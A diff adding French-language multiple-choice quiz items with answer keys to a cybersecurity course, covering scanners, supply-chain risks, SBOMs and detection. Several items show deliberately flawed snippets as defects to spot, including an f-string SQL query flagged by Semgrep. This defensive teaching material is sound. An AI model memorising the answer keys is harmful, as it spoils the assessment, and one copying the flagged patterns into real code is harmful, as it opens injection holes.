+          "id": "c",
+          "texte": "Le protocole devrait être udp"
+        },
+        {
+          "id": "d",
+          "texte": "Rien, c'est la configuration recommandée"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "0.0.0.0/0 sur le port 22 attire les robots de force brute du monde entier.",
+      "explication_erreur": "Le port et le protocole sont corrects ; c'est la source qui est trop large.",
+      "termes_lexique": [
+        "scan-iac",
+        "pare-feu"
+      ]
+    },
+    {
+      "id": "q-secsl-009",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-shift-left",
+      "difficulte": "intermediaire",
+      "enonce": "Que détecte Semgrep ici ?",
+      "extrait": {
+        "langage": "sortie",
+        "code": "$ semgrep scan --config auto\n  app/routes.py\n  python.lang.security.audit.formatted-sql-query\n     Detected possible formatted SQL query. Use parameterized queries instead.\n      42┆ cur.execute(f\"SELECT * FROM users WHERE id = {uid}\")"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Une erreur de syntaxe Python"
+        },
+        {
+          "id": "b",
+          "texte": "Une dépendance vulnérable"
+        },
+        {
+          "id": "c",
+          "texte": "Une requête SQL construite par formatage, donc une injection possible"
+        },
+        {
+          "id": "d",
+          "texte": "Un secret dans le code"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "C'est du SAST : il lit le code et repère le motif dangereux.",
+      "explication_erreur": "Les dépendances, c'est le SCA ; les secrets, Gitleaks.",
+      "termes_lexique": [
+        "sast",
+        "injection"
+      ]
+    },
+    {
+      "id": "q-secsl-010",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-shift-left",
+      "difficulte": "intermediaire",
+      "enonce": "Pourquoi lancer le DAST en préproduction plutôt qu'en production ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Il ne fonctionne pas en HTTPS"
+        },
+        {
+          "id": "b",
+          "texte": "La production n'a pas d'URL"
+        },
+        {
+          "id": "c",
+          "texte": "Il est plus rapide en préproduction"
+        },
+        {
+          "id": "d",
+          "texte": "Ses requêtes piégées peuvent modifier des données ou perturber le service"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "On l'exécute sur un environnement de recette proche de la prod, avec des données de test.",
+      "explication_erreur": "Le DAST fonctionne en HTTPS ; le problème est l'impact de ses tests.",
+      "termes_lexique": [
+        "dast"
+      ]
+    },
+    {
+      "id": "q-secsl-011",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-shift-left",
+      "difficulte": "intermediaire",
+      "enonce": "Quel outil choisir pour chaque besoin ? Trouver une CVE dans une bibliothèque npm utilisée par le projet.",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Un SCA comme Trivy ou Grype"
+        },
+        {
+          "id": "b",
+          "texte": "Un DAST comme ZAP"
+        },
+        {
+          "id": "c",
+          "texte": "Un détecteur de secrets"
+        },
+        {
+          "id": "d",
+          "texte": "Un scan d'IaC"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "Le SCA compare les versions des dépendances aux bases de vulnérabilités.",
+      "explication_erreur": "ZAP teste l'application qui tourne, pas la liste des paquets.",
+      "termes_lexique": [
+        "analyse-dependances"
+      ]
+    },
+    {
+      "id": "q-secsl-012",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-shift-left",
+      "difficulte": "intermediaire",
+      "enonce": "Comment traiter un résultat de SAST qui s'avère être un faux positif ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Désactiver l'outil"
+        },
+        {
+          "id": "b",
+          "texte": "Le marquer comme faux positif dans l'outil, avec une justification relue"
+        },
+        {
+          "id": "c",
+          "texte": "Supprimer le fichier concerné"
+        },
+        {
+          "id": "d",
+          "texte": "Ignorer tous les résultats de la même règle sans le noter"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "La justification garde une trace et l'alerte ne revient pas à chaque pipeline.",
+      "explication_erreur": "Désactiver l'outil ou une règle entière cache aussi les vrais problèmes.",
+      "termes_lexique": [
+        "sast"
+      ]
+    },
+    {
+      "id": "q-secsl-013",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-shift-left",
+      "difficulte": "avance",
+      "enonce": "Ce job de sécurité ne bloque jamais la merge request. Quel est le problème ?",
+      "extrait": {
+        "langage": "yaml",
+        "code": "trivy:\n  stage: securite\n  script: trivy fs --severity CRITICAL .\n  allow_failure: true"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "L'étape devrait s'appeler test"
+        },
+        {
+          "id": "b",
+          "texte": "Trivy ne connaît pas l'option --severity"
+        },
+        {
+          "id": "c",
+          "texte": "Sans --exit-code 1, Trivy réussit toujours, et allow_failure masque de toute façon l'échec"
+        },
+        {
+          "id": "d",
+          "texte": "Rien, c'est la bonne pratique"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "Ajoute --exit-code 1 et retire allow_failure pour les failles critiques corrigeables, quitte à ne bloquer que celles-là au début.",
+      "explication_erreur": "Un contrôle qui ne bloque jamais finit par être ignoré.",
+      "termes_lexique": [
+        "analyse-dependances",
+        "sast"
+      ]
+    },
+    {
+      "id": "q-secsl-014",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-shift-left",
+      "difficulte": "avance",
+      "enonce": "Une équipe active quinze scanners qui bloquent tout dès la première alerte. Que risque-t-il de se passer ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "La sécurité devient parfaite"
+        },
+        {
+          "id": "b",
+          "texte": "Le pipeline accélère"
+        },
+        {
+          "id": "c",
+          "texte": "Les scanners se corrigent entre eux"
+        },
+        {
+          "id": "d",
+          "texte": "Trop de bruit : les développeurs contournent ou désactivent les contrôles"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "Commence par bloquer seulement le grave et le nouveau, et traite le reste dans un backlog avec des délais.",
+      "explication_erreur": "Un excès d'alertes détruit la confiance dans les outils.",
+      "termes_lexique": [
+        "sast"
+      ]
+    },
+    {
+      "id": "q-secsl-015",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-shift-left",
+      "difficulte": "avance",
+      "enonce": "Dans ce schéma, quelle menace STRIDE vise la flèche « l'API écrit dans la base sans journal » ?",
+      "extrait": {
+        "langage": "texte",
+        "code": "[Navigateur] --HTTPS--> [API] --SQL--> [Base]\n                         (aucune trace de qui modifie quoi)"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "La répudiation : impossible de prouver qui a fait une modification"
+        },
+        {
+          "id": "b",
+          "texte": "Le déni de service"
+        },
+        {
+          "id": "c",
+          "texte": "L'usurpation d'identité"
+        },
+        {
+          "id": "d",
+          "texte": "La fuite d'information"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "La réponse : des journaux d'audit horodatés et protégés contre la modification.",
+      "explication_erreur": "Rien n'empêche ici l'accès ; c'est la preuve de qui a agi qui manque.",
+      "termes_lexique": [
+        "threat-modeling",
+        "siem"
+      ]
+    },
+    {
+      "id": "q-secsl-016",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-shift-left",
+      "difficulte": "avance",
+      "enonce": "Pourquoi garder une exception de scan d'IaC dans le code, à côté de la ressource concernée ?",
+      "extrait": {
+        "langage": "hcl",
+        "code": "resource \"aws_s3_bucket\" \"site_public\" {\n  #checkov:skip=CKV_AWS_20: site statique volontairement public, validé par la sécurité\n  bucket = \"www-exemple-fr\"\n}"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Pour accélérer Checkov"
+        },
+        {
+          "id": "b",
+          "texte": "L'exception est visible, justifiée, relue en merge request et ne masque pas les autres alertes"
+        },
+        {
+          "id": "c",
+          "texte": "Parce que les commentaires sont obligatoires en HCL"
+        },
+        {
+          "id": "d",
+          "texte": "Pour désactiver Checkov sur tout le dépôt"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "Elle ne vaut que pour cette règle et cette ressource, avec une raison écrite.",
+      "explication_erreur": "Une exception globale ou cachée dans la configuration du pipeline passerait inaperçue.",
+      "termes_lexique": [
+        "scan-iac"
+      ]
+    },
+    {
+      "id": "q-secsl-017",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-shift-left",
+      "difficulte": "avance",
+      "enonce": "Le DAST ne trouve rien sur une application, alors que le SAST signale une injection dans la page d'administration. Explication probable ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Le SAST se trompe forcément"
+        },
+        {
+          "id": "b",
+          "texte": "Le DAST ne détecte jamais les injections"
+        },
+        {
+          "id": "c",
+          "texte": "Le scanner DAST n'était pas authentifié et n'a jamais atteint la page d'administration"
+        },
+        {
+          "id": "d",
+          "texte": "La page n'existe pas"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "Configure le DAST avec un compte de test pour couvrir les pages protégées.",
+      "explication_erreur": "Les deux outils sont complémentaires : le DAST ne teste que ce qu'il atteint.",
+      "termes_lexique": [
+        "dast",
+        "sast"
+      ]
+    },
+    {
+      "id": "q-secsl-018",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-shift-left",
+      "difficulte": "avance",
+      "enonce": "Que gagne-t-on à transformer les menaces d'un atelier STRIDE en tests automatisés ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "L'atelier devient inutile"
+        },
+        {
+          "id": "b",
+          "texte": "Les tests remplacent le chiffrement"
+        },
+        {
+          "id": "c",
+          "texte": "Le pipeline n'a plus besoin de scanners"
+        },
+        {
+          "id": "d",
+          "texte": "Les protections décidées sont vérifiées à chaque merge request et ne régressent pas"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "Par exemple : un test qui vérifie qu'une route admin refuse un utilisateur simple.",
+      "explication_erreur": "Les tests complètent les scanners et l'atelier, ils ne les remplacent pas.",
+      "termes_lexique": [
+        "threat-modeling",
+        "controle-acces"
+      ]
+    },
+    {
+      "id": "q-secsc-001",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-supply-chain",
+      "difficulte": "debutant",
+      "enonce": "Qu'est-ce qu'un SBOM ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "La liste de tous les composants d'un logiciel avec leurs versions"
+        },
+        {
+          "id": "b",
+          "texte": "Un scanner de virus"
+        },
+        {
+          "id": "c",
+          "texte": "Un type de pare-feu"
+        },
+        {
+          "id": "d",
+          "texte": "Un format de journal"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "Comme une liste d'ingrédients : on sait tout de suite si une faille nous concerne.",
+      "explication_erreur": "Le SBOM ne détecte rien seul ; il sert d'inventaire aux scanners.",
+      "termes_lexique": [
+        "sbom"
+      ]
+    },
+    {
+      "id": "q-secsc-002",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-supply-chain",
+      "difficulte": "debutant",
+      "enonce": "Qu'est-ce qu'une CVE ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Un logiciel de sécurité"
+        },
+        {
+          "id": "b",
+          "texte": "Un identifiant public pour une vulnérabilité connue"
+        },
+        {
+          "id": "c",
+          "texte": "Un certificat TLS"
+        },
+        {
+          "id": "d",
+          "texte": "Une règle de pare-feu"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "Par exemple CVE-2021-44228 pour Log4Shell.",
+      "explication_erreur": "C'est un numéro de référence, pas un outil.",
+      "termes_lexique": [
+        "cve"
+      ]
+    },
+    {
+      "id": "q-secsc-003",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-supply-chain",
+      "difficulte": "debutant",
+      "enonce": "Que mesure le score CVSS ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "La probabilité qu'elle soit exploitée"
+        },
+        {
+          "id": "b",
+          "texte": "Le nombre de serveurs touchés"
+        },
+        {
+          "id": "c",
+          "texte": "La gravité technique d'une vulnérabilité, de 0 à 10"
+        },
+        {
+          "id": "d",
+          "texte": "Le coût de la correction"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "La probabilité d'exploitation, c'est l'EPSS.",
+      "explication_erreur": "CVSS ne connaît pas ton contexte ni le nombre de serveurs.",
+      "termes_lexique": [
+        "cvss-epss"
+      ]
+    },
+    {
+      "id": "q-secsc-004",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-supply-chain",
+      "difficulte": "debutant",
+      "enonce": "Pourquoi signer une image de conteneur ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Pour la rendre plus légère"
+        },
+        {
+          "id": "b",
+          "texte": "Pour la chiffrer"
+        },
+        {
+          "id": "c",
+          "texte": "Pour accélérer son téléchargement"
+        },
+        {
+          "id": "d",
+          "texte": "Pour prouver qui l'a construite et qu'elle n'a pas été modifiée"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "Le cluster peut refuser toute image non signée par la CI.",
+      "explication_erreur": "La signature ne cache ni ne compresse le contenu.",
+      "termes_lexique": [
+        "signature-artefacts"
+      ]
+    },
+    {
+      "id": "q-secsc-005",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-supply-chain",
+      "difficulte": "debutant",
+      "enonce": "Qu'est-ce que le typosquatting de paquets ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Publier un paquet malveillant au nom presque identique à un paquet populaire"
+        },
+        {
+          "id": "b",
+          "texte": "Une erreur de syntaxe"
+        },
+        {
+          "id": "c",
+          "texte": "Un paquet trop ancien"
+        },
+        {
+          "id": "d",
+          "texte": "Un paquet sans documentation"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "« reqeusts » au lieu de « requests » : une faute de frappe suffit à l'installer.",
+      "explication_erreur": "Le danger est volontaire : le paquet imite un nom connu.",
+      "termes_lexique": [
+        "sbom",
+        "analyse-dependances"
+      ]
+    },
+    {
+      "id": "q-secsc-006",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-supply-chain",
+      "difficulte": "intermediaire",
+      "enonce": "Pourquoi ce Dockerfile pose-t-il un problème de chaîne d'approvisionnement ?",
+      "extrait": {
+        "langage": "dockerfile",
+        "code": "FROM node:latest\nRUN npm install\nCOPY . ."
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "node n'existe pas sur Docker Hub"
+        },
+        {
+          "id": "b",
+          "texte": "latest change sans prévenir et npm install ignore le fichier de verrouillage : deux builds ne donnent pas la même image"
+        },
+        {
+          "id": "c",
+          "texte": "COPY doit être avant FROM"
+        },
+        {
+          "id": "d",
+          "texte": "Rien, c'est la bonne pratique"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "Épingle l'image par version ou digest et utilise npm ci avec package-lock.json.",
+      "explication_erreur": "Le problème n'est pas la syntaxe, mais la reproductibilité et le contrôle des versions.",
+      "termes_lexique": [
+        "sbom",
+        "image-docker"
+      ]
+    },
+    {
+      "id": "q-secsc-007",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-supply-chain",
+      "difficulte": "intermediaire",
+      "enonce": "Laquelle traiter en premier ?",
+      "extrait": {
+        "langage": "sortie",
+        "code": "CVE             Paquet       CVSS  EPSS   KEV   Exposé\nCVE-2024-1111   libxml2      9.8   0.002  non   non (outil de build)\nCVE-2024-2222   nginx        7.5   0.91   oui   oui (Internet)"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "CVE-2024-1111, car son CVSS est plus élevé"
+        },
+        {
+          "id": "b",
+          "texte": "Aucune, les scores sont sous 10"
+        },
+        {
+          "id": "c",
+          "texte": "CVE-2024-2222 : exploitée dans la nature, très probable et sur un service exposé"
+        },
+        {
+          "id": "d",
+          "texte": "Les deux en même temps sans priorité"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "Le contexte et l'exploitation réelle comptent plus que le score brut.",
+      "explication_erreur": "Un CVSS élevé sur un composant non exposé et peu exploité peut attendre un peu.",
+      "termes_lexique": [
+        "cvss-epss",
+        "cve"
+      ]
+    },
+    {
+      "id": "q-secsc-008",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-supply-chain",
+      "difficulte": "intermediaire",
+      "enonce": "Que fait cette commande ?",
+      "extrait": {
+        "langage": "bash",
+        "code": "syft registry.exemple.fr/api:1.4.2 -o cyclonedx-json > sbom.json\ngrype sbom:sbom.json --fail-on high"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Elle signe l'image"
+        },
+        {
+          "id": "b",
+          "texte": "Elle déploie l'image"
+        },
+        {
+          "id": "c",
+          "texte": "Elle supprime les paquets vulnérables"
+        },
+        {
+          "id": "d",
+          "texte": "Elle génère le SBOM de l'image, puis cherche les vulnérabilités hautes ou critiques et échoue s'il y en a"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "Syft fait l'inventaire, Grype compare aux bases de vulnérabilités.",
+      "explication_erreur": "Rien n'est signé, déployé ni corrigé : c'est une analyse.",
+      "termes_lexique": [
+        "sbom",
+        "analyse-dependances"
+      ]
+    },
+    {
+      "id": "q-secsc-009",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-supply-chain",
+      "difficulte": "intermediaire",
+      "enonce": "Que signifie ce message au déploiement ?",
+      "extrait": {
+        "langage": "log",
+        "code": "admission webhook \"kyverno\" denied the request:\npolicy verifier-signature: image registry.exemple.fr/api:1.4.2\nsignature mismatch: no matching signatures found"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "L'image n'a pas été signée par la CI attendue : Kyverno refuse de la lancer"
+        },
+        {
+          "id": "b",
+          "texte": "Le registre est en panne"
+        },
+        {
+          "id": "c",
+          "texte": "Le pod manque de mémoire"
+        },
+        {
+          "id": "d",
+          "texte": "Le tag 1.4.2 n'existe pas"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "C'est le comportement voulu. Vérifie que l'image vient du pipeline et a bien été signée.",
+      "explication_erreur": "Un registre en panne donnerait une erreur de téléchargement, pas un refus de signature.",
+      "termes_lexique": [
+        "signature-artefacts",
+        "kyverno"
+      ]
+    },
+    {
+      "id": "q-secsc-010",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-supply-chain",
+      "difficulte": "intermediaire",
+      "enonce": "Quel est le risque de cette étape GitHub Actions ?",
+      "extrait": {
+        "langage": "yaml",
+        "code": "- uses: un-auteur/deploy-action@main"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Aucun risque"
+        },
+        {
+          "id": "b",
+          "texte": "La branche main peut changer à tout moment, y compris avec du code malveillant, et s'exécuter avec les secrets du pipeline"
+        },
+        {
+          "id": "c",
+          "texte": "Le nom est trop long"
+        },
+        {
+          "id": "d",
+          "texte": "Les actions ne peuvent pas avoir de branche"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "Épingle l'action par son SHA de commit complet et limite les permissions du jeton.",
+      "explication_erreur": "Une action tierce s'exécute avec les droits du workflow : elle doit être figée.",
+      "termes_lexique": [
+        "signature-artefacts"
+      ]
+    },
+    {
+      "id": "q-secsc-011",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-supply-chain",
+      "difficulte": "intermediaire",
+      "enonce": "À quoi sert un SBOM le jour où une nouvelle faille critique est publiée ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "À corriger automatiquement la faille"
+        },
+        {
+          "id": "b",
+          "texte": "À prouver que l'application est sûre"
+        },
+        {
+          "id": "c",
+          "texte": "À savoir en quelques minutes quels produits et quelles versions contiennent le composant touché"
+        },
+        {
+          "id": "d",
+          "texte": "À rien, il faut relire tout le code"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "C'est l'usage clé constaté lors de Log4Shell : beaucoup d'équipes ne savaient pas où se trouvait la bibliothèque.",
+      "explication_erreur": "Le SBOM est un inventaire : il guide la correction, il ne la fait pas.",
+      "termes_lexique": [
+        "sbom"
+      ]
+    },
+    {
+      "id": "q-secsc-012",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-supply-chain",
+      "difficulte": "intermediaire",
+      "enonce": "Pourquoi référencer une image par digest plutôt que par tag ?",
+      "extrait": {
+        "langage": "yaml",
+        "code": "image: registry.exemple.fr/api@sha256:4f9c1e…"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "C'est plus court"
+        },
+        {
+          "id": "b",
+          "texte": "Les tags sont interdits par Kubernetes"
+        },
+        {
+          "id": "c",
+          "texte": "Le digest compresse l'image"
+        },
+        {
+          "id": "d",
+          "texte": "Le digest désigne un contenu exact et immuable ; un tag peut être déplacé vers une autre image"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "La signature Cosign porte aussi sur le digest.",
+      "explication_erreur": "Les tags sont autorisés, mais ils sont mutables.",
+      "termes_lexique": [
+        "hachage",
+        "signature-artefacts"
+      ]
+    },
+    {
+      "id": "q-secsc-013",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-supply-chain",
+      "difficulte": "avance",
+      "enonce": "Une entreprise utilise un paquet interne nommé « acme-utils » sur son registre privé. Un pirate publie « acme-utils » en version 99.0.0 sur le registre public. Que se passe-t-il ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Confusion de dépendances : l'outil de build peut préférer la version publique la plus haute et installer le paquet malveillant"
+        },
+        {
+          "id": "b",
+          "texte": "Rien, les noms sont uniques au monde"
+        },
+        {
+          "id": "c",
+          "texte": "Le build échoue toujours"
+        },
+        {
+          "id": "d",
+          "texte": "Le paquet public est automatiquement supprimé"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "Parades : un espace de noms réservé, un registre interne qui fait proxy avec règles de priorité, et des versions verrouillées.",
+      "explication_erreur": "Les registres public et privé sont indépendants : le même nom peut exister des deux côtés.",
+      "termes_lexique": [
+        "sbom",
+        "analyse-dependances"
+      ]
+    },
+    {
+      "id": "q-secsc-014",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-supply-chain",
+      "difficulte": "avance",
+      "enonce": "Que vérifie précisément cette commande ?",
+      "extrait": {
+        "langage": "bash",
+        "code": "cosign verify registry.exemple.fr/api@sha256:4f9c… \\\n  --certificate-identity-regexp 'https://gitlab.com/equipe/api//.gitlab-ci.yml@refs/heads/main' \\\n  --certificate-oidc-issuer https://gitlab.com"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Que l'image n'a aucune CVE"
+        },
+        {
+          "id": "b",
+          "texte": "Que l'image a été signée par le pipeline du projet equipe/api sur la branche main, via l'identité OIDC de GitLab"
+        },
+        {
+          "id": "c",
+          "texte": "Que l'image est plus récente que la précédente"
+        },
+        {
+          "id": "d",
+          "texte": "Que le registre est joignable"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "Signature sans clé : l'identité du pipeline est inscrite dans le certificat et le journal de transparence.",
+      "explication_erreur": "Une signature ne dit rien des vulnérabilités ; c'est le rôle du scan.",
+      "termes_lexique": [
+        "signature-artefacts",
+        "oidc-jwt"
+      ]
+    },
+    {
+      "id": "q-secsc-015",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-supply-chain",
+      "difficulte": "avance",
+      "enonce": "Qu'apporte le niveau SLSA « build sur une plateforme hébergée avec provenance signée » ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "L'artefact n'a plus de vulnérabilités"
+        },
+        {
+          "id": "b",
+          "texte": "Le code est relu automatiquement"
+        },
+        {
+          "id": "c",
+          "texte": "On peut prouver par quel pipeline, depuis quelle source et avec quelles étapes un artefact a été construit"
+        },
+        {
+          "id": "d",
+          "texte": "Les tests deviennent inutiles"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "La provenance empêche de faire passer un binaire construit sur un poste personnel pour un build officiel.",
+      "explication_erreur": "SLSA porte sur l'intégrité du processus de build, pas sur la qualité du code.",
+      "termes_lexique": [
+        "signature-artefacts"
+      ]
+    },
+    {
+      "id": "q-secsc-016",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-supply-chain",
+      "difficulte": "avance",
+      "enonce": "Le scanner signale une CVE critique dans une bibliothèque, mais la fonction vulnérable n'est jamais appelée. Que faire ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Ignorer définitivement"
+        },
+        {
+          "id": "b",
+          "texte": "Bloquer toutes les mises en production jusqu'à la correction"
+        },
+        {
+          "id": "c",
+          "texte": "Supprimer le scanner"
+        },
+        {
+          "id": "d",
+          "texte": "Documenter l'analyse (par exemple dans un fichier VEX), baisser la priorité et mettre à jour à la prochaine occasion"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "Le VEX indique qu'un produit n'est pas affecté et pourquoi. On garde la mise à jour au programme.",
+      "explication_erreur": "Ignorer sans trace ou tout bloquer sont deux extrêmes : on décide sur le contexte, par écrit.",
+      "termes_lexique": [
+        "cvss-epss",
+        "sbom"
+      ]
+    },
+    {
+      "id": "q-secsc-017",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-supply-chain",
+      "difficulte": "avance",
+      "enonce": "Pourquoi le pipeline CI/CD est-il une cible de choix pour un attaquant ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Il a accès au code, aux secrets et au droit de déployer en production : le compromettre touche tous les utilisateurs"
+        },
+        {
+          "id": "b",
+          "texte": "Parce qu'il est lent"
+        },
+        {
+          "id": "c",
+          "texte": "Parce qu'il n'a pas de journaux"
+        },
+        {
+          "id": "d",
+          "texte": "Parce qu'il tourne sous Windows"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "L'attaque SolarWinds a inséré du code pendant le build. Limite les droits des runners, protège les branches et signe les artefacts.",
+      "explication_erreur": "Ce n'est pas une question de performance : c'est son niveau d'accès qui attire.",
+      "termes_lexique": [
+        "signature-artefacts",
+        "moindre-privilege"
+      ]
+    },
+    {
+      "id": "q-secsc-018",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-supply-chain",
+      "difficulte": "avance",
+      "enonce": "Un mainteneur d'une petite bibliothèque très utilisée se fait voler son compte sur le registre de paquets. Quelle protection côté consommateur limite le risque ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Utiliser toujours la dernière version"
+        },
+        {
+          "id": "b",
+          "texte": "Verrouiller les versions, relire les mises à jour avant de les accepter et vérifier la provenance des paquets"
+        },
+        {
+          "id": "c",
+          "texte": "Désactiver le fichier de verrouillage"
+        },
+        {
+          "id": "d",
+          "texte": "Installer les paquets en root"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "Les outils comme Renovate proposent les mises à jour en merge request, avec un délai avant adoption.",
+      "explication_erreur": "Prendre automatiquement la dernière version installe la version piégée dès sa publication.",
+      "termes_lexique": [
+        "analyse-dependances",
+        "sbom"
+      ]
+    },
+    {
+      "id": "q-secde-001",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-detection",
+      "difficulte": "debutant",
+      "enonce": "Que signifie durcir un serveur ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Lui ajouter de la RAM"
+        },
+        {
+          "id": "b",
+          "texte": "Le mettre dans une salle climatisée"
+        },
+        {
+          "id": "c",
+          "texte": "Réduire sa surface d'attaque en retirant ou fermant ce qui n'est pas nécessaire"
+        },
+        {
+          "id": "d",
+          "texte": "Changer son nom"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "Moins de services, moins de droits, moins de portes ouvertes.",
+      "explication_erreur": "Il s'agit de configuration de sécurité, pas de matériel.",
+      "termes_lexique": [
+        "durcissement"
+      ]
+    },
+    {
+      "id": "q-secde-002",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-detection",
+      "difficulte": "debutant",
+      "enonce": "Pourquoi envoyer les journaux sur une autre machine ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Pour libérer de la place uniquement"
+        },
+        {
+          "id": "b",
+          "texte": "Parce que journalctl ne fonctionne pas"
+        },
+        {
+          "id": "c",
+          "texte": "Pour les rendre publics"
+        },
+        {
+          "id": "d",
+          "texte": "Un attaquant qui prend la main sur le serveur peut effacer ses journaux locaux"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "Centralisés et en lecture seule, ils restent disponibles pour l'enquête.",
+      "explication_erreur": "La place est un bénéfice secondaire ; la raison principale est la preuve.",
+      "termes_lexique": [
+        "siem"
+      ]
+    },
+    {
+      "id": "q-secde-003",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-detection",
+      "difficulte": "debutant",
+      "enonce": "Qu'est-ce qu'un SIEM ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Un outil qui centralise et corrèle les journaux pour détecter des attaques"
+        },
+        {
+          "id": "b",
+          "texte": "Un antivirus pour téléphone"
+        },
+        {
+          "id": "c",
+          "texte": "Un gestionnaire de mots de passe"
+        },
+        {
+          "id": "d",
+          "texte": "Un format de certificat"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "Wazuh ou Elastic Security en sont des exemples.",
+      "explication_erreur": "Il ne protège pas un poste directement : il observe et alerte.",
+      "termes_lexique": [
+        "siem"
+      ]
+    },
+    {
+      "id": "q-secde-004",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-detection",
+      "difficulte": "debutant",
+      "enonce": "Pendant un incident, quelle est en général la première action après avoir confirmé l'attaque ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Tout réinstaller immédiatement"
+        },
+        {
+          "id": "b",
+          "texte": "Contenir : isoler la machine ou révoquer les accès compromis"
+        },
+        {
+          "id": "c",
+          "texte": "Publier un message sur les réseaux sociaux"
+        },
+        {
+          "id": "d",
+          "texte": "Attendre la fin de la semaine"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "On limite d'abord les dégâts, en gardant les preuves.",
+      "explication_erreur": "Réinstaller tout de suite efface les traces dont l'enquête a besoin.",
+      "termes_lexique": [
